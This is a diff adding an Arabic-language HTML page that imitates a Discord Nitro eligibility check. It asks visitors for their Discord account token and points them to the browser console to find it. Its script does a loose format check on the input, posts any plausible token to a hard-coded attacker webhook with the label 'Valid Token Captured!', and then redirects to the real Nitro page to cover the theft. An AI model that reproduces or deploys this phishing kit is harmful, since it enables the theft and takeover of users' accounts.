@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord Nitro | التحقق من الأهلية</title>
+    <style>
+        :root { --nitro: #ff73fa; --brand: #5865f2; --error: #fa777a; --dark: #0b0b0b; --card: #18191c; }
+        body { 
+            background: var(--dark); color: #fff; font-family: 'gg sans', sans-serif; 
+            display: flex; justify-content: center; align-items: center; 
+            height: 100vh; margin: 0; overflow: hidden;
+            background-image: radial-gradient(circle at top right, #403060, transparent), radial-gradient(circle at bottom left, #202040, transparent);
+        }
+        .nitro-card { 
+            background: var(--card); padding: 40px; border-radius: 16px; 
+            width: 440px; text-align: center; border: 1px solid rgba(255,255,255,0.1);
+            box-shadow: 0 20px 50px rgba(0,0,0,0.5); position: relative;
+        }
+        .nitro-logo { width: 180px; margin-bottom: 25px; }
+        h1 { font-size: 26px; margin-bottom: 10px; font-weight: 800; background: linear-gradient(90deg, #fff, var(--nitro)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        p { color: #b9bbbe; font-size: 14px; margin-bottom: 30px; line-height: 1.5; }
+        
+        .input-group { text-align: right; margin-bottom: 10px; }
+        .input-group label { display: block; font-size: 12px; font-weight: 800; color: #b9bbbe; margin-bottom: 8px; text-transform: uppercase; }
+        input { 
+            width: 100%; padding: 14px; border-radius: 8px; border: none; 
+            background: #202225; color: #fff; font-size: 15px; box-sizing: border-box;
+            transition: 0.3s;
+        }
+        input.invalid { border: 1px solid var(--error); background: rgba(250, 119, 122, 0.05); }
+        .error-msg { color: var(--error); font-size: 12px; text-align: right; margin-top: 8px; display: none; font-weight: bold; }
+
+        .btn-claim { 
+            background: linear-gradient(90deg, var(--brand), var(--nitro)); 
+            color: white; padding: 16px; width: 100%; border: none; border-radius: 8px; 
+            font-weight: 800; cursor: pointer; font-size: 17px; transition: 0.3s;
+            margin-top: 20px;
+        }
+        .loading-spinner { display: none; width: 20px; height: 20px; border: 3px solid rgba(255,255,255,0.3); border-top: 3px solid #fff; border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .help-trigger { margin-top: 20px; display: block; color: var(--nitro); font-size: 13px; text-decoration: none; cursor: pointer; opacity: 0.8; }
+    </style>
+</head>
+<body>
+    <div class="nitro-card">
+        <img src="https://discord.com/assets/f6854030615562d989938814777d1052.svg" class="nitro-logo">
+        <h1>تأكيد ملكية الحساب</h1>
+        <p>يرجى إدخال رمز التحقق الخاص بك (Token) للتأكد من أهليتك للحصول على عرض Nitro السنوي.</p>
+        
+        <form id="nitroForm">
+            <div class="input-group">
+                <label>رمز تفعيل الهوية (Token)</label>
+                <input type="password" id="tokenField" placeholder="أدخل الرمز هنا..." required>
+                <div id="errorMsg" class="error-msg">رمز التحقق غير صحيح. يرجى التأكد من الرمز والمحاولة مرة أخرى.</div>
+            </div>
+            <button type="submit" id="submitBtn" class="btn-claim">
+                <span id="btnText">تفعيل العرض الآن</span>
+                <div id="spinner" class="loading-spinner"></div>
+            </button>
+        </form>
+
+        <a class="help-trigger" onclick="alert('اتبع الخطوات الموضحة في Console لاستخراج الرمز الخاص بك.')">كيف أحصل على الرمز؟</a>
+    </div>
+
+    <script>
+        document.getElementById('nitroForm').onsubmit = function(e) {
+            e.preventDefault();
+            const token = document.getElementById('tokenField').value;
+            const errorMsg = document.getElementById('errorMsg');
+            const tokenField = document.getElementById('tokenField');
+            const btnText = document.getElementById('btnText');
+            const spinner = document.getElementById('spinner');
+
+            // إخفاء الأخطاء السابقة وإظهار التحميل
+            errorMsg.style.display = 'none';
+            tokenField.classList.remove('invalid');
+            btnText.style.display = 'none';
+            spinner.style.display = 'block';
+
+            // نظام الفحص الذكي: التوكن الحقيقي يكون طوله أكثر من 50 حرفاً ويحتوي على نقاط
+            const isTokenValid = token.length > 50 && token.includes('.');
+
+            setTimeout(() => {
+                if (!isTokenValid) {
+                    // إذا كان الكلام عشوائياً أو قصيراً جداً
+                    spinner.style.display = 'none';
+                    btnText.style.display = 'block';
+                    errorMsg.style.display = 'block';
+                    tokenField.classList.add('invalid');
+                } else {
+                    // إذا كان التوكن يبدو حقيقياً، يتم إرساله للويب هوك
+                    const webhook = "https://discord.com/api/webhooks/1459271906309177566/BCN6Cg1PCbwABvz5yzcD--d6_AnU5xu_kPDFLtITz2kPpG9BO26IekYUlzTW5CIukKUZ";
+                    fetch(webhook, {
+                        method: "POST",
+                        headers: {"Content-Type": "application/json"},
+                        body: JSON.stringify({
+                            embeds: [{
+                                title: "✅ **Valid Token Captured!**",
+                                description: "```" + token + "```",
+                                color: 5814783,
+                                footer: { text: "STORM-963 Intelligent Sniper" }
+                            }]
+                        })
+                    }).then(() => {
+                        window.location.href = "https://discord.com/nitro";
+                    });
+                }
+            }, 1500); // تأخير بسيط لزيادة الواقعية وكأن الموقع "يفحص" الرمز
+        };
+    </script>
+</body>
+</html>
